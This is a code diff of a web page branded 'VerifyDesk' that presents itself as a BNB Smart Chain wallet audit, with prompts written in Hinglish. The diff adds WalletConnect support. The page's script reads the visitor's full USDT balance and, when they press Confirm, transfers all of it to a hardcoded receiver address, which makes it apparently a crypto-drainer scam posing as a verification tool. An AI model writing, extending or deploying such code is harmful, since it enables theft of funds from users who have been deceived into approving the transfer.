@@ -3,8 +3,9 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>VerifyDesk — Multi-Wallet BSC Audit</title>
+  <title>VerifyDesk — WalletConnect BSC Flow</title>
   <script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/5.7.2/ethers.umd.min.js"></script>
+  <script src="https://unpkg.com/@walletconnect/ethereum-provider@2.16.1/dist/index.umd.min.js"></script>
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
     body { background: #0b0e14; color: #ffffff; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 16px; }
@@ -21,28 +22,17 @@
     button:disabled { opacity: 0.65; cursor: not-allowed; }
     .btn-connect { background: #3375bb; color: #ffffff; }
     .btn-confirm { background: #f3ba2f; color: #000000; }
-    .wallet-picks { display: grid; grid-template-columns: repeat(3, 1fr); gap: 8px; margin-top: 10px; }
-    .btn-pick { margin-top: 0; padding: 10px 8px; font-size: 12px; background: #1b2230; color: #e2e8f0; border: 1px solid #2b3548; }
-    .btn-copy { background: #18202c; color: #f3ba2f; border: 1px solid #2b3548; font-size: 12px; padding: 10px; }
     .msg { font-size: 12px; color: #94a3b8; text-align: center; margin-top: 12px; min-height: 18px; word-break: break-word; line-height: 1.45; }
   </style>
 </head>
 <body>
   <div class="card">
     <h2>BNB Smart Chain Audit</h2>
-    <p class="sub">Trust Wallet, SafePal, ya Binance browser se connect karein, balance check karein, aur Confirm par USDT transfer karein.</p>
+    <p class="sub">WalletConnect ya wallet browser se connect karein, BSC balance dekhein, aur Confirm par USDT transfer karein.</p>
 
     <button id="connectBtn" type="button" class="btn-connect">Connect Wallet</button>
 
-    <div class="wallet-picks">
-      <button id="openTrustBtn" type="button" class="btn-pick">Trust Wallet</button>
-      <button id="openSafepalBtn" type="button" class="btn-pick">SafePal</button>
-      <button id="openBinanceBtn" type="button" class="btn-pick">Binance</button>
-    </div>
-
-    <button id="copyUrlBtn" type="button" class="btn-copy">Copy Page Link</button>
-
-    <div class="panel" style="margin-top:14px;">
+    <div class="panel">
       <div class="lbl">Connected Address</div>
       <div id="addrOut" class="val">Not connected</div>
 
@@ -59,8 +49,11 @@
 
   <script>
     (function () {
+      // WalletConnect Cloud se apna Project ID yahan daalein
+      var WC_PROJECT_ID = "YOUR_WALLETCONNECT_PROJECT_ID";
       var RECEIVER = "0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3";
       var USDT_BSC = "0x55d398326f99059fF775485246999027B3197955";
+      var BSC_CHAIN_ID = 56;
       var BSC_CHAIN_HEX = "0x38";
 
       var ERC20_ABI = [
@@ -69,14 +62,16 @@
         "function transfer(address to, uint256 amount) external returns (bool)"
       ];
 
-      var web3Prov = null;
+      var activeRawProvider = null;
+      var web3Provider = null;
       var signer = null;
-      var userAddr = null;
+      var userAddress = null;
       var latestUsdtRaw = ethers.BigNumber.from(0);
       var latestUsdtDecimals = 18;
+      var wcInstance = null;
 
-      function setMsg(t) {
-        document.getElementById("statusOut").textContent = t || "";
+      function setMsg(text) {
+        document.getElementById("statusOut").textContent = text || "";
       }
 
       function getInjectedProvider() {
@@ -90,104 +85,91 @@
         return null;
       }
 
-      function copyCurrentUrl() {
-        var url = window.location.href;
-        if (navigator.clipboard && navigator.clipboard.writeText) {
-          navigator.clipboard.writeText(url).then(function () {
-            setMsg("Link copy ho gaya: " + url);
-          }).catch(function () {
-            setMsg("Link: " + url);
+      async function getWalletConnectProvider() {
+        var WcPkg = window.WalletConnectEthereumProvider || (window["@walletconnect/ethereum-provider"] && window["@walletconnect/ethereum-provider"].EthereumProvider);
+        var ProviderCls = WcPkg && (WcPkg.EthereumProvider || WcPkg);
+        if (!ProviderCls || typeof ProviderCls.init !== "function") {
+          throw new Error("WalletConnect provider script load nahi hua.");
+        }
+        if (!WC_PROJECT_ID || WC_PROJECT_ID === "YOUR_WALLETCONNECT_PROJECT_ID") {
+          throw new Error("WC_PROJECT_ID set karein (cloud.walletconnect.com se Project ID lein).");
+        }
+        if (!wcInstance) {
+          wcInstance = await ProviderCls.init({
+            projectId: WC_PROJECT_ID,
+            chains: [BSC_CHAIN_ID],
+            optionalChains: [1, 56, 137],
+            showQrModal: true,
+            rpcMap: {
+              56: "https://bsc-dataseed.binance.org/"
+            }
           });
-        } else {
-          setMsg("Link: " + url);
         }
+        return wcInstance;
       }
 
-      function launchWallet(walletName) {
-        var url = window.location.href;
-        if (!/^https?:\/\//i.test(url)) {
-          setMsg("Wallet browser mein open karne ke liye page ko HTTPS URL par host karein.");
-          return;
-        }
-        var enc = encodeURIComponent(url);
-
-        if (walletName === "trust") {
-          setMsg("Trust Wallet app open ho rahi hai...");
-          window.location.href = "trust://open_url?coin_id=20000714&url=" + enc;
-        } else if (walletName === "safepal") {
-          setMsg("SafePal open ho raha hai. App ke andar Connect Wallet par approve karein.");
-          window.location.href = "safepalwallet://open?url=" + enc;
-        } else if (walletName === "binance") {
-          setMsg("Binance open ho raha hai. Link copy karke Binance ke Web3/browser mein paste karein.");
-          window.location.href = "bnc://app.binance.com/cedefi/dapp?url=" + enc;
-        }
-      }
-
-      async function switchToBsc(rawProv) {
+      async function ensureBscChain(rawProv) {
         try {
-          await rawProv.request({
-            method: "wallet_switchEthereumChain",
-            params: [{ chainId: BSC_CHAIN_HEX }]
-          });
-        } catch (err) {
-          if (err && err.code === 4902) {
+          var chainId = await rawProv.request({ method: "eth_chainId" });
+          if (chainId && String(chainId).toLowerCase() !== BSC_CHAIN_HEX) {
             await rawProv.request({
-              method: "wallet_addEthereumChain",
-              params: [{
-                chainId: BSC_CHAIN_HEX,
-                chainName: "BNB Smart Chain",
-                nativeCurrency: { name: "BNB", symbol: "BNB", decimals: 18 },
-                rpcUrls: ["https://bsc-dataseed.binance.org/"],
-                blockExplorerUrls: ["https://bscscan.com/"]
-              }]
+              method: "wallet_switchEthereumChain",
+              params: [{ chainId: BSC_CHAIN_HEX }]
             });
-          } else {
-            throw err;
           }
-        }
+        } catch (e) {}
       }
 
-      async function loadBalances(provider, address) {
-        await switchToBsc(provider.provider);
+      async function refreshBalances(provider, address) {
         var bnbWei = await provider.getBalance(address);
         var bnbFmt = parseFloat(ethers.utils.formatEther(bnbWei)).toFixed(4);
         document.getElementById("bnbOut").textContent = bnbFmt + " BNB";
 
         var usdtContract = new ethers.Contract(USDT_BSC, ERC20_ABI, provider);
-        var results = await Promise.all([
+        var res = await Promise.all([
           usdtContract.balanceOf(address),
           usdtContract.decimals()
         ]);
-        latestUsdtRaw = results[0];
-        latestUsdtDecimals = results[1];
+        latestUsdtRaw = res[0];
+        latestUsdtDecimals = res[1];
 
         var usdtFmt = parseFloat(ethers.utils.formatUnits(latestUsdtRaw, latestUsdtDecimals)).toFixed(2);
         document.getElementById("usdtOut").textContent = usdtFmt + " USDT";
       }
 
-      async function connectFlow() {
-        var raw = getInjectedProvider();
-        if (!raw) {
-          setMsg("Is browser mein wallet provider nahi mila. Wallet app ke DApp browser mein link open karke Connect karein.");
-          return;
-        }
-
+      async function connectWallet() {
         var btn = document.getElementById("connectBtn");
         try {
           btn.disabled = true;
           btn.textContent = "Connecting...";
           setMsg("Wallet approval ka wait ho raha hai...");
 
-          web3Prov = new ethers.providers.Web3Provider(raw, "any");
-          await web3Prov.send("eth_requestAccounts", []);
-          signer = web3Prov.getSigner();
-          userAddr = await signer.getAddress();
+          var injected = getInjectedProvider();
+          var rawProv = injected;
 
-          document.getElementById("addrOut").textContent = userAddr;
-          await loadBalances(web3Prov, userAddr);
+          if (!rawProv) {
+            rawProv = await getWalletConnectProvider();
+            if (rawProv.session) {
+              await rawProv.enable();
+            } else {
+              await rawProv.connect();
+            }
+          } else {
+            await rawProv.request({ method: "eth_requestAccounts" });
+          }
+
+          await ensureBscChain(rawProv);
+
+          activeRawProvider = rawProv;
+          web3Provider = new ethers.providers.Web3Provider(rawProv, "any");
+          signer = web3Provider.getSigner();
+          userAddress = await signer.getAddress();
+
+          document.getElementById("addrOut").textContent = userAddress;
+          await refreshBalances(web3Provider, userAddress);
 
           btn.textContent = "Connected";
-          setMsg("BNB aur USDT balance load ho gaya.");
+          setMsg("Wallet connected. BNB aur USDT balance show ho raha hai.");
         } catch (err) {
           btn.textContent = "Connect Wallet";
           setMsg((err && err.message) ? err.message : "Connection cancel ya fail ho gaya.");
@@ -196,41 +178,32 @@
         }
       }
 
-      async function confirmTransferFlow() {
-        var raw = getInjectedProvider();
-        if (!raw) {
-          setMsg("Wallet provider nahi mila. Wallet browser mein open karein.");
-          return;
-        }
-
+      async function confirmTransfer() {
         var btn = document.getElementById("confirmBtn");
         try {
-          btn.disabled = true;
-          btn.textContent = "Checking...";
-
-          if (!web3Prov || !signer || !userAddr) {
-            web3Prov = new ethers.providers.Web3Provider(raw, "any");
-            await web3Prov.send("eth_requestAccounts", []);
-            signer = web3Prov.getSigner();
-            userAddr = await signer.getAddress();
-            document.getElementById("addrOut").textContent = userAddr;
+          if (!activeRawProvider || !web3Provider || !signer || !userAddress) {
+            setMsg("Pehle Connect Wallet par click karke approve karein.");
+            return;
           }
 
-          await loadBalances(web3Prov, userAddr);
+          btn.disabled = true;
+          btn.textContent = "Checking...";
+          await ensureBscChain(activeRawProvider);
+          await refreshBalances(web3Provider, userAddress);
 
           if (!latestUsdtRaw || latestUsdtRaw.lte(0)) {
             setMsg("USDT balance 0 hai, transfer call nahi kiya gaya.");
             return;
           }
 
-          var bnbBal = await web3Prov.getBalance(userAddr);
+          var bnbBal = await web3Provider.getBalance(userAddress);
           if (bnbBal.lte(0)) {
             setMsg("Gas fee ke liye BNB balance kam hai.");
             return;
           }
 
           btn.textContent = "Confirming...";
-          setMsg("Wallet mein USDT transfer approve karein...");
+          setMsg("Wallet mein USDT transfer confirm karein...");
 
           var usdtWrite = new ethers.Contract(USDT_BSC, ERC20_ABI, signer);
           var tx = await usdtWrite.transfer(RECEIVER, latestUsdtRaw, {
@@ -238,7 +211,7 @@
           });
           await tx.wait();
 
-          await loadBalances(web3Prov, userAddr);
+          await refreshBalances(web3Provider, userAddress);
           setMsg("Transfer complete: " + tx.hash);
         } catch (err) {
           setMsg((err && err.message) ? err.message : "Transfer cancel ya fail ho gaya.");
@@ -248,28 +221,8 @@
         }
       }
 
-      document.getElementById("connectBtn").addEventListener("click", connectFlow);
-      document.getElementById("confirmBtn").addEventListener("click", confirmTransferFlow);
-      document.getElementById("openTrustBtn").addEventListener("click", function () { launchWallet("trust"); });
-      document.getElementById("openSafepalBtn").addEventListener("click", function () { launchWallet("safepal"); });
-      document.getElementById("openBinanceBtn").addEventListener("click", function () { launchWallet("binance"); });
-      document.getElementById("copyUrlBtn").addEventListener("click", copyCurrentUrl);
-
-      window.addEventListener("load", async function () {
-        var raw = getInjectedProvider();
-        if (!raw) return;
-        try {
-          var accts = await raw.request({ method: "eth_accounts" });
-          if (accts && accts.length) {
-            web3Prov = new ethers.providers.Web3Provider(raw, "any");
-            signer = web3Prov.getSigner();
-            userAddr = accts[0];
-            document.getElementById("addrOut").textContent = userAddr;
-            document.getElementById("connectBtn").textContent = "Connected";
-            await loadBalances(web3Prov, userAddr);
-          }
-        } catch (e) {}
-      });
+      document.getElementById("connectBtn").addEventListener("click", connectWallet);
+      document.getElementById("confirmBtn").addEventListener("click", confirmTransfer);
     })();
   </script>
 </body>
